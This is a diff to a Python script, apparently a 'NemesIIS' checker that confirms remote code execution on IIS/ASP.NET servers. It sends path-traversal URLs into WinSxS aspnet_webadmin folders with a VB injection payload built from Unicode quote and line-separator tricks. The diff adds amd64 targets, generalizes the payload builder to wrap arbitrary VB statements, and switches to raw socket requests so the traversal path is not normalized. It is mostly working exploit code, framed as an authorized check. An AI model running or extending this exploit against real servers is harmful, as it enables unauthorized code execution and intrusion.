@@ -7,13 +7,13 @@ on a system you are authorized to test. A missing marker is inconclusive.
 """
 
 import argparse
+import http.client
 import secrets
+import socket
 import ssl
 import string
 import sys
-import urllib.error
 import urllib.parse
-import urllib.request
 
 CHECK_HEADER = "X-NemesIIS-Check"
 PATH_PADDING_LENGTH = 42
@@ -22,14 +22,20 @@ UNICODE_RIGHT_QUOTE = "\u201d"
 UNICODE_LINE_SEP = "\u2028"
 
 # Publicly documented WinSxS component versions. The exact component is
-# OS/update dependent, so callers can supply --winsxs for inventory results.
+# architecture/OS/update dependent, so callers can supply --winsxs.
 WINSXS_TARGETS = [
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_9e7d724a3f25ca75",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15920.100_none_e62aa92153a1f37b",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_ef6ed2fb18694515",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_ed855a5f1b45acc8",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_a32f2ffde6101ad9",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15912.0_none_f151494915932ca3",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_b50de10ff887351c",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_fcbb17e70d035e22",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_ef68d661186ea5c4",
+    "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.161_none_9c8db9a4a9f36602",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.161_none_e43af07bbe6f8f08",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15744.551_none_e43af837be6f8353",
     "x86_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15552.17062_none_5c076eac410995cb",
@@ -55,19 +61,14 @@ def build_traversal(depth: int, separator: str = "/") -> str:
     return separator + separator.join([".."] * depth) if separator == "\\" else separator.join(["..."] * depth)
 
 
-def build_check_payload(marker: str) -> str:
-    """Build the public marker-only VB payload."""
-    if not marker or any(character not in string.ascii_letters + string.digits for character in marker):
-        raise ValueError("marker must contain only ASCII letters and digits")
-
+def build_vb_payload(code_lines) -> str:
+    """Wrap VB statements in the documented NemesIIS injection contract."""
     lines = [
         f":{UNICODE_RIGHT_QUOTE},1)",
         "#If P=0",
         "End Sub",
         "Shared Sub New",
-        "Dim r=HttpContext.Current.Response",
-        f"r.Headers({UNICODE_LEFT_QUOTE}{CHECK_HEADER}{UNICODE_RIGHT_QUOTE})={UNICODE_LEFT_QUOTE}{marker}{UNICODE_RIGHT_QUOTE}",
-        "r.End",
+        *code_lines,
         "End Sub",
         "Sub R(__ctrl)",
         "#Const P=1",
@@ -75,6 +76,18 @@ def build_check_payload(marker: str) -> str:
         "'",
     ]
     return UNICODE_LINE_SEP.join(lines)
+
+
+def build_check_payload(marker: str) -> str:
+    """Build the public marker-only VB payload."""
+    if not marker or any(character not in string.ascii_letters + string.digits for character in marker):
+        raise ValueError("marker must contain only ASCII letters and digits")
+
+    return build_vb_payload([
+        "Dim r=HttpContext.Current.Response",
+        f"r.Headers({UNICODE_LEFT_QUOTE}{CHECK_HEADER}{UNICODE_RIGHT_QUOTE})={UNICODE_LEFT_QUOTE}{marker}{UNICODE_RIGHT_QUOTE}",
+        "r.End",
+    ])
 
 
 def build_check_url(
@@ -111,6 +124,53 @@ def make_ssl_context(verify_ssl: bool):
     return context
 
 
+def build_http_request(url: str, headers=None) -> bytes:
+    """Build the exact HTTP/1.1 bytes without normalizing the request target."""
+    parsed = urllib.parse.urlsplit(url)
+    if parsed.scheme not in {"http", "https"} or not parsed.netloc:
+        raise ValueError("url must be an absolute http:// or https:// URL")
+
+    request_target = parsed.path or "/"
+    if parsed.query:
+        request_target += f"?{parsed.query}"
+    fields = {
+        "Host": parsed.netloc,
+        "User-Agent": "NemesIIS-Authorized-Check/1.2",
+        "Connection": "close",
+    }
+    fields.update(headers or {})
+    lines = [f"GET {request_target} HTTP/1.1"]
+    for name, value in fields.items():
+        if not name or any(character in name for character in "\r\n:"):
+            raise ValueError("invalid HTTP header name")
+        if any(character in str(value) for character in "\r\n"):
+            raise ValueError("invalid HTTP header value")
+        lines.append(f"{name}: {value}")
+    return ("\r\n".join(lines) + "\r\n\r\n").encode("ascii")
+
+
+def send_http_request(url: str, headers=None, timeout: int = 15, verify_ssl: bool = True):
+    """Send exact request bytes over TCP/TLS and return status, headers, and body."""
+    parsed = urllib.parse.urlsplit(url)
+    host = parsed.hostname
+    port = parsed.port or (443 if parsed.scheme == "https" else 80)
+    connection = socket.create_connection((host, port), timeout=timeout)
+    if parsed.scheme == "https":
+        context = make_ssl_context(verify_ssl) or ssl.create_default_context()
+        connection = context.wrap_socket(connection, server_hostname=host)
+
+    response = None
+    try:
+        connection.sendall(build_http_request(url, headers))
+        response = http.client.HTTPResponse(connection)
+        response.begin()
+        return response.status, response.headers, response.read()
+    finally:
+        if response is not None:
+            response.close()
+        connection.close()
+
+
 def check_target(
     target: str,
     physical_depth: int = 8,
@@ -131,29 +191,20 @@ def check_target(
         "status_code": None,
         "error": None,
     }
-    context = make_ssl_context(verify_ssl)
-
     for winsxs_folder in winsxs_targets or WINSXS_TARGETS:
         url = build_check_url(target, physical_depth, resume_depth, winsxs_folder, payload)
-        request = urllib.request.Request(
-            url,
-            headers={"User-Agent": "NemesIIS-Authorized-Check/1.1"},
-        )
         try:
-            response = urllib.request.urlopen(request, timeout=timeout, context=context)
-        except urllib.error.HTTPError as error:
-            response = error
-        except urllib.error.URLError as error:
-            result["error"] = str(error.reason)
-            continue
+            status, headers, _body = send_http_request(
+                url, timeout=timeout, verify_ssl=verify_ssl
+            )
         except Exception as error:
             result["error"] = str(error)
             continue
 
         result["reachable"] = True
-        result["status_code"] = response.status
+        result["status_code"] = status
         result["error"] = None
-        if response.headers.get(CHECK_HEADER) == marker:
+        if headers.get(CHECK_HEADER) == marker:
             result["code_execution_confirmed"] = True
             result["winsxs_folder"] = winsxs_folder
             return result
